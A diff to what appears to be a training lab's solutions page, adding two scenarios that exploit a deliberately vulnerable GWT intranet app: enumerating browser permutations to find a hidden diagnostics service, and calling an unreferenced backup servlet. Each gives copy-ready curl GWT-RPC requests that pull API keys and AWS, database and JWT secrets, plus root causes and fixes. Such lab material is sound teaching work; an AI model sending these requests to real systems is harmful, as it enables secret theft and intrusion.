@@ -246,6 +246,8 @@
                 <a class="toc-link" href="#scenario-4">4. DTO Tampering</a>
                 <a class="toc-link" href="#scenario-5">5. Stored HTML Injection</a>
                 <a class="toc-link" href="#scenario-6">6. XSRF Bypass</a>
+                <a class="toc-link" href="#scenario-7">7. Permutation-Only Service</a>
+                <a class="toc-link" href="#scenario-8">8. Hidden Backend Service</a>
             </div>
             <div class="toolbar-actions">
                 <button type="button" class="btn-outline" id="btnExpandAll">Expand All</button>
@@ -631,6 +633,110 @@ After:  ...|ROLE_ADMIN|...
                     <p style="margin-top: 8px;">
                         <strong>Remediation:</strong> Fail closed when <code>xsrfToken</code> is missing or empty, and
                         compare it in constant time against a cryptographically random token bound to the user's server-side <code>HttpSession</code>.
+                    </p>
+                </div>
+            </details>
+        </section>
+
+        <!-- Scenario 7 -->
+        <section id="scenario-7" class="card">
+            <div class="card-header">
+                <h2 class="card-title">Scenario 7: Permutation-Specific Service Exposure</h2>
+                <span class="severity-badge sev-high">High</span>
+            </div>
+            <p>
+                Enumerate all GWT permutations in <code>intranet.nocache.js</code> to discover
+                <code>DiagnosticsService</code>, which is compiled exclusively into the <code>gecko1_8</code>
+                (Firefox) permutation and stripped from the <code>safari</code> (Chrome/WebKit) permutation.
+            </p>
+            <div class="meta-grid">
+                <div><span class="meta-label">Endpoint</span><code>/intranet/diagnosticsService</code></div>
+                <div><span class="meta-label">RPC Method</span><code>getServerDiagnostics()</code></div>
+                <div><span class="meta-label">Target Permutation</span><code>gecko1_8</code> (Firefox)</div>
+            </div>
+
+            <details class="spoiler">
+                <summary>Walkthrough &amp; Solution</summary>
+                <div class="spoiler-body">
+                    <ol>
+                        <li>When browsing with Chrome/Edge/Safari, GWT loads the <code>safari</code> permutation, which dead-code-eliminates <code>DiagnosticsService</code>.</li>
+                        <li>Inspect <code>/intranet/intranet.nocache.js</code> to find both compiled permutation hashes (<code>safari</code> and <code>gecko1_8</code>).</li>
+                        <li>Fetch the other permutation's <code>&lt;HASH&gt;.cache.js</code> (or switch your browser <code>User-Agent</code> to Firefox and reload the portal).</li>
+                        <li>Notice the automatic background call to <code>POST /intranet/diagnosticsService</code> invoking <code>getServerDiagnostics</code>.</li>
+                        <li>Replay or inspect the <code>//OK[...]</code> response to read internal JVM details, H2 database URL, internal API key, and internal admin host.</li>
+                    </ol>
+                    <div class="code-block-wrap">
+                        <button type="button" class="copy-btn" data-copy>Copy</button>
+                        <pre>curl -s -X POST https://apex-gwt-intranet.onrender.com/intranet/diagnosticsService \
+  -H "Content-Type: text/x-gwt-rpc; charset=utf-8" \
+  -H "X-GWT-Permutation: &lt;GECKO_PERMUTATION_HASH&gt;" \
+  --data-raw "7|0|4|https://apex-gwt-intranet.onrender.com/intranet/|&lt;GWT_RPC_POLICY_HASH&gt;|com.apex.intranet.client.service.DiagnosticsService|getServerDiagnostics|1|2|3|4|0|"</pre>
+                    </div>
+                </div>
+            </details>
+
+            <details class="spoiler">
+                <summary>Root Cause &amp; Remediation</summary>
+                <div class="spoiler-body">
+                    <p>
+                        <strong>Root Cause:</strong> <code>ApexIntranet.gwt.xml</code> uses <code>&lt;replace-with&gt;</code>
+                        on <code>user.agent</code> to bind <code>GeckoDiagnosticsHelper</code> only for <code>gecko1_8</code>,
+                        while <code>DiagnosticsServiceImpl</code> exposes sensitive environment details with no authentication check.
+                    </p>
+                    <p style="margin-top: 8px;">
+                        <strong>Remediation:</strong> Never rely on client-side permutation gating to hide endpoints.
+                        Enforce authentication and <code>ROLE_ADMIN</code> authorization on the server in <code>DiagnosticsServiceImpl</code>.
+                    </p>
+                </div>
+            </details>
+        </section>
+
+        <!-- Scenario 8 -->
+        <section id="scenario-8" class="card">
+            <div class="card-header">
+                <h2 class="card-title">Scenario 8: Completely Hidden Backend Service</h2>
+                <span class="severity-badge sev-critical">Critical</span>
+            </div>
+            <p>
+                Invoke an unreferenced backend GWT-RPC servlet (<code>/intranet/backupService</code>) that is
+                not present in any client JavaScript permutation or <code>.gwt.rpc</code> serialization policy.
+            </p>
+            <div class="meta-grid">
+                <div><span class="meta-label">Endpoint</span><code>/intranet/backupService</code></div>
+                <div><span class="meta-label">RPC Method</span><code>exportVaultSecrets(String)</code></div>
+                <div><span class="meta-label">Client Visibility</span>Absent from all <code>.cache.js</code> files</div>
+            </div>
+
+            <details class="spoiler">
+                <summary>Walkthrough &amp; Solution</summary>
+                <div class="spoiler-body">
+                    <ol>
+                        <li>Because <code>BackupService</code> is never passed to <code>GWT.create(...)</code> in client code, it does not appear in any permutation's <code>.cache.js</code> or <code>.gwt.rpc</code> file.</li>
+                        <li>Discover <code>/intranet/backupService</code> via <code>WEB-INF/web.xml</code> review or endpoint wordlist enumeration.</li>
+                        <li>Send a raw GWT-RPC v7 request calling <code>com.apex.intranet.client.service.BackupService</code> method <code>exportVaultSecrets</code> with a <code>java.lang.String</code> argument.</li>
+                        <li>Because <code>BackupServiceImpl</code> falls back to <code>RPC.getDefaultSerializationPolicy()</code> when no <code>.gwt.rpc</code> file is found, the call succeeds and returns internal AWS, DB, and JWT secrets.</li>
+                    </ol>
+                    <div class="code-block-wrap">
+                        <button type="button" class="copy-btn" data-copy>Copy</button>
+                        <pre>curl -s -X POST https://apex-gwt-intranet.onrender.com/intranet/backupService \
+  -H "Content-Type: text/x-gwt-rpc; charset=utf-8" \
+  -H "X-GWT-Permutation: StrongNamePlaceholder" \
+  --data-raw "7|0|6|https://apex-gwt-intranet.onrender.com/intranet/|UNUSED_POLICY|com.apex.intranet.client.service.BackupService|exportVaultSecrets|java.lang.String/2004016611|backup_internal|1|2|3|4|1|5|6|"</pre>
+                    </div>
+                </div>
+            </details>
+
+            <details class="spoiler">
+                <summary>Root Cause &amp; Remediation</summary>
+                <div class="spoiler-body">
+                    <p>
+                        <strong>Root Cause:</strong> <code>BackupServiceImpl</code> is registered in <code>web.xml</code>
+                        with no authentication or authorization checks, and overrides <code>doGetSerializationPolicy</code>
+                        to accept <code>LegacySerializationPolicy</code> when no <code>.gwt.rpc</code> policy exists.
+                    </p>
+                    <p style="margin-top: 8px;">
+                        <strong>Remediation:</strong> Remove unused/legacy servlets from <code>web.xml</code>, require strict
+                        authentication and role checks on all endpoints, and never fall back to permissive serialization policies.
                     </p>
                 </div>
             </details>
